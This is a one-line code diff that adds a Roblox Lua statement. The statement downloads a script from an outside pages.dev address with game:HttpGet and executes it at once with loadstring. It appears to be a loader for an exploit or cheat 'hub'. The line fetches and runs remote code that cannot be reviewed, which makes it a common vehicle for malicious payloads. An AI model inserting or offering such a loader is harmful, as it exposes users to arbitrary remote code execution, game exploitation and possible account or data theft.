@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://infinityhubb.pages.dev"))()
